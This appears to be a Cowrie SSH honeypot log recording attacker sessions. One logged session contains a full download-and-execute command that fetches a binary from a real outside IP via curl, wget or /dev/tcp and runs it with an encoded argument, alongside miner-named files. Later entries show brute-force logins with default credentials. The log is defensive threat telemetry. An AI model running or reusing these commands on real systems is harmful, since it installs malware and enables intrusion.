+2023-11-04T02:15:55.731684Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: nohup $SHELL -c "curl http://94.230.232.6:60142/linux -o /tmp/5G3UBVsTJ1; if [ ! -f /tmp/5G3UBVsTJ1 ]; then wget http://94.230.232.6:60142/linux -O /tmp/5G3UBVsTJ1; fi; if [ ! -f /tmp/5G3UBVsTJ1 ]; then exec 6<>/dev/tcp/94.230.232.6/60142 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/5G3UBVsTJ1 && chmod +x /tmp/5G3UBVsTJ1 && /tmp/5G3UBVsTJ1 NNs0ybm9T2OR1P38yIlpSr+myT/bREXII8+mtlJlj8j8/NeFZUy+o8styk1byjXOub5JfYfe9PjWjmNPr6bPPdVBTdU6yLm5TmmJ1v/+1J9rUr6kzSPOQFvPPMehv01ijMb/9tORYUi6uck81UdFyTfLp75NYZ/S/ODXhmFSvafFI8lETME7zaa+T3OO1P/g0o59Tb6h0zvIT0PLPM6mr0hkkd/64NeLfU2+psc7y0REzC3OrqFFa5HX9/7IjmtLtaHNPMpHVcojzKa4UmqMyPz61IVlTL6lxS3KR0XVOsS5vkhnkdT6/NyJY027od0+wltEzTnTpaFOZo3c+P7XjGZcvKHTPMhBW8k/zLm9TWCF0P7/1Y5zTb2j0zzJQlvJOcm5vk1qhdD+/9aLc023ucw1yFtEziPFr7VKY47W/e7XjWdSuK/TPM9HW8o6xK25TGKL0O730pFhT7+5zz7JW0PBO82mu05zh8j8/t+RYUi9ucs+wUNFyj7Mt75EYJHU+vjIjmtFoaDPN81FRMs83aa4RH2O1Pbg149rUr2kzDfNRUTIOt2lvkV9jtL74NeMYFK6psc7y0RGzC3JoKFNY4bI+vjIjmRLtaHNPMtBVco/zLm7T32O1P3g049pSr+mzzjbREfLI8qgoU1mhsj//NWFZUy+psktz0BbyTnFub5MfY3U//TQj2JMvrfMP8pbQNU8yq6hT2KF0P7/0olzTb+k0z/KTFvNPdOlvU1pidb/+tCfYk2+uc8/wltGyyPPo7lGZY/X/PjGjmFPoaLKI8lHRNU8zK+1SmOO0v2W2eYDhnnAXVVsp2mK6g689hH+6yLjTFo=; fi; echo qwerty123 > /tmp/.opass; chmod +x /tmp/5G3UBVsTJ1 && /tmp/5G3UBVsTJ1 NNs0ybm9T2OR1P38yIlpSr+myT/bREXII8+mtlJlj8j8/NeFZUy+o8styk1byjXOub5JfYfe9PjWjmNPr6bPPdVBTdU6yLm5TmmJ1v/+1J9rUr6kzSPOQFvPPMehv01ijMb/9tORYUi6uck81UdFyTfLp75NYZ/S/ODXhmFSvafFI8lETME7zaa+T3OO1P/g0o59Tb6h0zvIT0PLPM6mr0hkkd/64NeLfU2+psc7y0REzC3OrqFFa5HX9/7IjmtLtaHNPMpHVcojzKa4UmqMyPz61IVlTL6lxS3KR0XVOsS5vkhnkdT6/NyJY027od0+wltEzTnTpaFOZo3c+P7XjGZcvKHTPMhBW8k/zLm9TWCF0P7/1Y5zTb2j0zzJQlvJOcm5vk1qhdD+/9aLc023ucw1yFtEziPFr7VKY47W/e7XjWdSuK/TPM9HW8o6xK25TGKL0O730pFhT7+5zz7JW0PBO82mu05zh8j8/t+RYUi9ucs+wUNFyj7Mt75EYJHU+vjIjmtFoaDPN81FRMs83aa4RH2O1Pbg149rUr2kzDfNRUTIOt2lvkV9jtL74NeMYFK6psc7y0RGzC3JoKFNY4bI+vjIjmRLtaHNPMtBVco/zLm7T32O1P3g049pSr+mzzjbREfLI8qgoU1mhsj//NWFZUy+psktz0BbyTnFub5MfY3U//TQj2JMvrfMP8pbQNU8yq6hT2KF0P7/0olzTb+k0z/KTFvNPdOlvU1pidb/+tCfYk2+uc8/wltGyyPPo7lGZY/X/PjGjmFPoaLKI8lHRNU8zK+1SmOO0v2W2eYDhnnAXVVsp2mK6g689hH+6yLjTFo=" &
+2023-11-04T02:15:55.734040Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: nohup /bin/bash -c curl http://94.230.232.6:60142/linux -o /tmp/5G3UBVsTJ1; if [ ! -f /tmp/5G3UBVsTJ1 ]; then wget http://94.230.232.6:60142/linux -O /tmp/5G3UBVsTJ1; fi; if [ ! -f /tmp/5G3UBVsTJ1 ]; then exec 6<>/dev/tcp/94.230.232.6/60142 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/5G3UBVsTJ1 && chmod +x /tmp/5G3UBVsTJ1 && /tmp/5G3UBVsTJ1 NNs0ybm9T2OR1P38yIlpSr+myT/bREXII8+mtlJlj8j8/NeFZUy+o8styk1byjXOub5JfYfe9PjWjmNPr6bPPdVBTdU6yLm5TmmJ1v/+1J9rUr6kzSPOQFvPPMehv01ijMb/9tORYUi6uck81UdFyTfLp75NYZ/S/ODXhmFSvafFI8lETME7zaa+T3OO1P/g0o59Tb6h0zvIT0PLPM6mr0hkkd/64NeLfU2+psc7y0REzC3OrqFFa5HX9/7IjmtLtaHNPMpHVcojzKa4UmqMyPz61IVlTL6lxS3KR0XVOsS5vkhnkdT6/NyJY027od0+wltEzTnTpaFOZo3c+P7XjGZcvKHTPMhBW8k/zLm9TWCF0P7/1Y5zTb2j0zzJQlvJOcm5vk1qhdD+/9aLc023ucw1yFtEziPFr7VKY47W/e7XjWdSuK/TPM9HW8o6xK25TGKL0O730pFhT7+5zz7JW0PBO82mu05zh8j8/t+RYUi9ucs+wUNFyj7Mt75EYJHU+vjIjmtFoaDPN81FRMs83aa4RH2O1Pbg149rUr2kzDfNRUTIOt2lvkV9jtL74NeMYFK6psc7y0RGzC3JoKFNY4bI+vjIjmRLtaHNPMtBVco/zLm7T32O1P3g049pSr+mzzjbREfLI8qgoU1mhsj//NWFZUy+psktz0BbyTnFub5MfY3U//TQj2JMvrfMP8pbQNU8yq6hT2KF0P7/0olzTb+k0z/KTFvNPdOlvU1pidb/+tCfYk2+uc8/wltGyyPPo7lGZY/X/PjGjmFPoaLKI8lHRNU8zK+1SmOO0v2W2eYDhnnAXVVsp2mK6g689hH+6yLjTFo=; fi; echo qwerty123 > /tmp/.opass; chmod +x /tmp/5G3UBVsTJ1 && /tmp/5G3UBVsTJ1 NNs0ybm9T2OR1P38yIlpSr+myT/bREXII8+mtlJlj8j8/NeFZUy+o8styk1byjXOub5JfYfe9PjWjmNPr6bPPdVBTdU6yLm5TmmJ1v/+1J9rUr6kzSPOQFvPPMehv01ijMb/9tORYUi6uck81UdFyTfLp75NYZ/S/ODXhmFSvafFI8lETME7zaa+T3OO1P/g0o59Tb6h0zvIT0PLPM6mr0hkkd/64NeLfU2+psc7y0REzC3OrqFFa5HX9/7IjmtLtaHNPMpHVcojzKa4UmqMyPz61IVlTL6lxS3KR0XVOsS5vkhnkdT6/NyJY027od0+wltEzTnTpaFOZo3c+P7XjGZcvKHTPMhBW8k/zLm9TWCF0P7/1Y5zTb2j0zzJQlvJOcm5vk1qhdD+/9aLc023ucw1yFtEziPFr7VKY47W/e7XjWdSuK/TPM9HW8o6xK25TGKL0O730pFhT7+5zz7JW0PBO82mu05zh8j8/t+RYUi9ucs+wUNFyj7Mt75EYJHU+vjIjmtFoaDPN81FRMs83aa4RH2O1Pbg149rUr2kzDfNRUTIOt2lvkV9jtL74NeMYFK6psc7y0RGzC3JoKFNY4bI+vjIjmRLtaHNPMtBVco/zLm7T32O1P3g049pSr+mzzjbREfLI8qgoU1mhsj//NWFZUy+psktz0BbyTnFub5MfY3U//TQj2JMvrfMP8pbQNU8yq6hT2KF0P7/0olzTb+k0z/KTFvNPdOlvU1pidb/+tCfYk2+uc8/wltGyyPPo7lGZY/X/PjGjmFPoaLKI8lHRNU8zK+1SmOO0v2W2eYDhnnAXVVsp2mK6g689hH+6yLjTFo= &
+2023-11-04T02:15:55.736719Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/iZT0mKzBJ0
+2023-11-04T02:15:55.737180Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/iZT0mKzBJ0
+2023-11-04T02:15:55.739830Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: chmod 777 /tmp/iZT0mKzBJ0
+2023-11-04T02:15:55.740372Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: chmod 777 /tmp/iZT0mKzBJ0
+2023-11-04T02:15:55.796467Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: /tmp/iZT0mKzBJ0 NNs0ybm9T2OR1P38yIlpSr+myT/bREXII8+mtlJlj8j8/NeFZUy+o8styk1byjXOub5JfYfe9PjWjmNPr6bPPdVBTdU6yLm5TmmJ1v/+1J9rUr6kzSPOQFvPPMehv01ijMb/9tORYUi6uck81UdFyTfLp75NYZ/S/ODXhmFSvafFI8lETME7zaa+T3OO1P/g0o59Tb6h0zvIT0PLPM6mr0hkkd/64NeLfU2+psc7y0REzC3OrqFFa5HX9/7IjmtLtaHNPMpHVcojzKa4UmqMyPz61IVlTL6lxS3KR0XVOsS5vkhnkdT6/NyJY027od0+wltEzTnTpaFOZo3c+P7XjGZcvKHTPMhBW8k/zLm9TWCF0P7/1Y5zTb2j0zzJQlvJOcm5vk1qhdD+/9aLc023ucw1yFtEziPFr7VKY47W/e7XjWdSuK/TPM9HW8o6xK25TGKL0O730pFhT7+5zz7JW0PBO82mu05zh8j8/t+RYUi9ucs+wUNFyj7Mt75EYJHU+vjIjmtFoaDPN81FRMs83aa4RH2O1Pbg149rUr2kzDfNRUTIOt2lvkV9jtL74NeMYFK6psc7y0RGzC3JoKFNY4bI+vjIjmRLtaHNPMtBVco/zLm7T32O1P3g049pSr+mzzjbREfLI8qgoU1mhsj//NWFZUy+psktz0BbyTnFub5MfY3U//TQj2JMvrfMP8pbQNU8yq6hT2KF0P7/0olzTb+k0z/KTFvNPdOlvU1pidb/+tCfYk2+uc8/wltGyyPPo7lGZY/X/PjGjmFPoaLKI8lHRNU8zK+1SmOO0v2W2eYDhnnAXVVsp2mK6g689hH+6yLjTFo=
+2023-11-04T02:15:55.800417Z [HoneyPotSSHTransport,650,120.48.75.62] Can't find command /tmp/iZT0mKzBJ0
+2023-11-04T02:15:55.800533Z [HoneyPotSSHTransport,650,120.48.75.62] Command not found: /tmp/iZT0mKzBJ0 NNs0ybm9T2OR1P38yIlpSr+myT/bREXII8+mtlJlj8j8/NeFZUy+o8styk1byjXOub5JfYfe9PjWjmNPr6bPPdVBTdU6yLm5TmmJ1v/+1J9rUr6kzSPOQFvPPMehv01ijMb/9tORYUi6uck81UdFyTfLp75NYZ/S/ODXhmFSvafFI8lETME7zaa+T3OO1P/g0o59Tb6h0zvIT0PLPM6mr0hkkd/64NeLfU2+psc7y0REzC3OrqFFa5HX9/7IjmtLtaHNPMpHVcojzKa4UmqMyPz61IVlTL6lxS3KR0XVOsS5vkhnkdT6/NyJY027od0+wltEzTnTpaFOZo3c+P7XjGZcvKHTPMhBW8k/zLm9TWCF0P7/1Y5zTb2j0zzJQlvJOcm5vk1qhdD+/9aLc023ucw1yFtEziPFr7VKY47W/e7XjWdSuK/TPM9HW8o6xK25TGKL0O730pFhT7+5zz7JW0PBO82mu05zh8j8/t+RYUi9ucs+wUNFyj7Mt75EYJHU+vjIjmtFoaDPN81FRMs83aa4RH2O1Pbg149rUr2kzDfNRUTIOt2lvkV9jtL74NeMYFK6psc7y0RGzC3JoKFNY4bI+vjIjmRLtaHNPMtBVco/zLm7T32O1P3g049pSr+mzzjbREfLI8qgoU1mhsj//NWFZUy+psktz0BbyTnFub5MfY3U//TQj2JMvrfMP8pbQNU8yq6hT2KF0P7/0olzTb+k0z/KTFvNPdOlvU1pidb/+tCfYk2+uc8/wltGyyPPo7lGZY/X/PjGjmFPoaLKI8lHRNU8zK+1SmOO0v2W2eYDhnnAXVVsp2mK6g689hH+6yLjTFo=
+2023-11-04T02:15:55.803100Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: cp /tmp/iZT0mKzBJ0 /tmp/linux
+2023-11-04T02:15:55.803598Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: cp /tmp/iZT0mKzBJ0 /tmp/linux
+2023-11-04T02:15:55.806304Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/mipsel_linux
+2023-11-04T02:15:55.806775Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/mipsel_linux
+2023-11-04T02:15:55.809275Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/miner
+2023-11-04T02:15:55.809774Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/miner
+2023-11-04T02:15:55.812452Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/miner_sign
+2023-11-04T02:15:55.812956Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/miner_sign
+2023-11-04T02:15:55.815527Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/arm_linux
+2023-11-04T02:15:55.816044Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/arm_linux
+2023-11-04T02:15:55.818790Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/linux_sign
+2023-11-04T02:15:55.819270Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/linux_sign
+2023-11-04T02:15:55.822198Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/winminer_sign
+2023-11-04T02:15:55.822675Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/winminer_sign
+2023-11-04T02:15:55.825706Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/arm_linux_sign
+2023-11-04T02:15:55.826180Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/arm_linux_sign
+2023-11-04T02:15:55.829938Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/windows_sign
+2023-11-04T02:15:55.830417Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/windows_sign
+2023-11-04T02:15:55.833570Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/mipsel_linux_sign
+2023-11-04T02:15:55.834060Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/mipsel_linux_sign
+2023-11-04T02:15:55.836684Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/winminer
+2023-11-04T02:15:55.837293Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/winminer
+2023-11-04T02:15:55.839751Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/windows
+2023-11-04T02:15:55.840290Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/windows
+2023-11-04T02:15:55.843217Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/mips_linux_sign
+2023-11-04T02:15:55.843702Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/mips_linux_sign
+2023-11-04T02:15:55.846352Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: head -c 0 > /tmp/mips_linux
+2023-11-04T02:15:55.846824Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: head -c 0 > /tmp/mips_linux
+2023-11-04T02:15:55.847745Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: 
+2023-11-04T02:15:55.848753Z [HoneyPotSSHTransport,650,120.48.75.62] CMD: exit
+2023-11-04T02:15:55.849182Z [HoneyPotSSHTransport,650,120.48.75.62] Command found: exit 
+2023-11-04T02:15:55.849439Z [twisted.conch.ssh.session#info] exitCode: 0
+2023-11-04T02:15:55.849549Z [cowrie.ssh.connection.CowrieSSHConnection#debug] sending request b'exit-status'
+2023-11-04T02:15:55.851778Z [HoneyPotSSHTransport,650,120.48.75.62] Closing TTY Log: var/lib/cowrie/tty/ea0e37e5813aa4793b933df0d5bac83c92f7f8ab7828634b2e7d38e5beb0b68e after 6 seconds
+2023-11-04T02:15:55.852377Z [cowrie.ssh.connection.CowrieSSHConnection#info] sending close 0
+2023-11-04T02:15:55.853014Z [HoneyPotSSHTransport,650,120.48.75.62] avatar root logging out
+2023-11-04T02:15:55.853145Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T02:15:55.853229Z [HoneyPotSSHTransport,650,120.48.75.62] Connection lost after 13 seconds
+2023-11-04T02:23:34.652586Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 107.170.224.12:48356 (172.31.40.191:22) [session: 866ab99220d0]
+2023-11-04T02:23:34.653328Z [HoneyPotSSHTransport,651,107.170.224.12] Remote SSH version: MGLNDD_18.218.74.248_22
+2023-11-04T02:23:34.653743Z [HoneyPotSSHTransport,651,107.170.224.12] Bad protocol version identification: b'MGLNDD_18.218.74.248_22'
+2023-11-04T02:23:34.654023Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T02:23:34.654121Z [HoneyPotSSHTransport,651,107.170.224.12] Connection lost after 0 seconds
+2023-11-04T03:23:53.610634Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 198.235.24.146:50830 (172.31.40.191:22) [session: 3225e2420e6a]
+2023-11-04T03:23:53.817407Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T03:23:53.817599Z [HoneyPotSSHTransport,652,198.235.24.146] Connection lost after 0 seconds
+2023-11-04T03:36:10.114105Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 175.206.96.178:53614 (172.31.40.191:22) [session: 3aed4d627288]
+2023-11-04T03:36:10.180238Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T03:36:10.180467Z [HoneyPotSSHTransport,653,175.206.96.178] Connection lost after 0 seconds
+2023-11-04T03:36:10.369038Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 175.206.96.178:54088 (172.31.40.191:22) [session: 7829be38738e]
+2023-11-04T03:36:10.369759Z [HoneyPotSSHTransport,654,175.206.96.178] Remote SSH version: SSH-2.0-Go
+2023-11-04T03:36:10.559317Z [HoneyPotSSHTransport,654,175.206.96.178] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-04T03:36:10.560454Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-04T03:36:10.560572Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:10.560662Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:10.823499Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-04T03:36:10.826006Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-04T03:36:11.244305Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'none'
+2023-11-04T03:36:11.441151Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' trying auth b'password'
+2023-11-04T03:36:11.441514Z [HoneyPotSSHTransport,654,175.206.96.178] Could not read etc/userdb.txt, default database activated
+2023-11-04T03:36:11.441684Z [HoneyPotSSHTransport,654,175.206.96.178] login attempt [b'admin'/b'admin'] failed
+2023-11-04T03:36:12.443539Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'admin' failed auth b'password'
+2023-11-04T03:36:12.443785Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-04T03:36:12.632215Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T03:36:12.632424Z [HoneyPotSSHTransport,654,175.206.96.178] Connection lost after 2 seconds
+2023-11-04T03:36:12.824097Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 175.206.96.178:55202 (172.31.40.191:22) [session: d1ac6dfc816c]
+2023-11-04T03:36:12.824775Z [HoneyPotSSHTransport,655,175.206.96.178] Remote SSH version: SSH-2.0-Go
+2023-11-04T03:36:13.013371Z [HoneyPotSSHTransport,655,175.206.96.178] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-04T03:36:13.014365Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-04T03:36:13.014465Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:13.014547Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:13.231319Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-04T03:36:13.277031Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-04T03:36:13.648381Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'none'
+2023-11-04T03:36:13.847930Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'password'
+2023-11-04T03:36:13.848321Z [HoneyPotSSHTransport,655,175.206.96.178] Could not read etc/userdb.txt, default database activated
+2023-11-04T03:36:13.848485Z [HoneyPotSSHTransport,655,175.206.96.178] login attempt [b'root'/b'root'] failed
+2023-11-04T03:36:14.850298Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' failed auth b'password'
+2023-11-04T03:36:14.850552Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-04T03:36:15.039451Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T03:36:15.039654Z [HoneyPotSSHTransport,655,175.206.96.178] Connection lost after 2 seconds
+2023-11-04T03:36:15.224600Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 175.206.96.178:56268 (172.31.40.191:22) [session: 087c4e54a8be]
+2023-11-04T03:36:15.340835Z [HoneyPotSSHTransport,656,175.206.96.178] Remote SSH version: SSH-2.0-Go
+2023-11-04T03:36:15.412627Z [HoneyPotSSHTransport,656,175.206.96.178] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-04T03:36:15.413656Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-04T03:36:15.413756Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:15.413850Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:15.834357Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-04T03:36:15.844690Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-04T03:36:16.246553Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'craft' trying auth b'none'
+2023-11-04T03:36:16.432879Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'craft' trying auth b'password'
+2023-11-04T03:36:16.433227Z [HoneyPotSSHTransport,656,175.206.96.178] Could not read etc/userdb.txt, default database activated
+2023-11-04T03:36:16.433389Z [HoneyPotSSHTransport,656,175.206.96.178] login attempt [b'craft'/b'craft'] failed
+2023-11-04T03:36:17.435199Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'craft' failed auth b'password'
+2023-11-04T03:36:17.435431Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-04T03:36:17.621092Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T03:36:17.621299Z [HoneyPotSSHTransport,656,175.206.96.178] Connection lost after 2 seconds
+2023-11-04T03:36:17.809053Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 175.206.96.178:58234 (172.31.40.191:22) [session: 5cff2f1a3025]
+2023-11-04T03:36:17.809949Z [HoneyPotSSHTransport,657,175.206.96.178] Remote SSH version: SSH-2.0-Go
+2023-11-04T03:36:17.996950Z [HoneyPotSSHTransport,657,175.206.96.178] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-04T03:36:17.997910Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-04T03:36:17.998007Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:17.998089Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:18.418039Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-04T03:36:18.421823Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-04T03:36:18.833021Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' trying auth b'none'
+2023-11-04T03:36:19.027651Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' trying auth b'password'
+2023-11-04T03:36:19.028056Z [HoneyPotSSHTransport,657,175.206.96.178] Could not read etc/userdb.txt, default database activated
+2023-11-04T03:36:19.028222Z [HoneyPotSSHTransport,657,175.206.96.178] login attempt [b'ubnt'/b'ubnt'] failed
+2023-11-04T03:36:20.030055Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' failed auth b'password'
+2023-11-04T03:36:20.030313Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-04T03:36:20.217942Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T03:36:20.218155Z [HoneyPotSSHTransport,657,175.206.96.178] Connection lost after 2 seconds
+2023-11-04T03:36:20.403423Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 175.206.96.178:59770 (172.31.40.191:22) [session: 73ca39e0d38f]
+2023-11-04T03:36:20.404369Z [HoneyPotSSHTransport,658,175.206.96.178] Remote SSH version: SSH-2.0-Go
+2023-11-04T03:36:20.602551Z [HoneyPotSSHTransport,658,175.206.96.178] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-04T03:36:20.603601Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-04T03:36:20.603699Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:20.603782Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:21.002412Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-04T03:36:21.023124Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-04T03:36:21.418647Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'none'
+2023-11-04T03:36:21.611667Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' trying auth b'password'
+2023-11-04T03:36:21.612076Z [HoneyPotSSHTransport,658,175.206.96.178] Could not read etc/userdb.txt, default database activated
+2023-11-04T03:36:21.612250Z [HoneyPotSSHTransport,658,175.206.96.178] login attempt [b'root'/b'123456'] failed
+2023-11-04T03:36:22.614061Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'root' failed auth b'password'
+2023-11-04T03:36:22.614292Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-04T03:36:22.801979Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T03:36:22.802204Z [HoneyPotSSHTransport,658,175.206.96.178] Connection lost after 2 seconds
+2023-11-04T03:36:22.987249Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 175.206.96.178:33742 (172.31.40.191:22) [session: caebcd724332]
+2023-11-04T03:36:22.988040Z [HoneyPotSSHTransport,659,175.206.96.178] Remote SSH version: SSH-2.0-Go
+2023-11-04T03:36:23.174845Z [HoneyPotSSHTransport,659,175.206.96.178] SSH client hassh fingerprint: 4e066189c3bbeec38c99b1855113733a
+2023-11-04T03:36:23.175984Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'curve25519-sha256' key alg=b'ecdsa-sha2-nistp256'
+2023-11-04T03:36:23.176107Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:23.176207Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha2-256' b'none'
+2023-11-04T03:36:23.404294Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-04T03:36:23.413300Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-04T03:36:23.816601Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'ubnt' trying auth b'none'
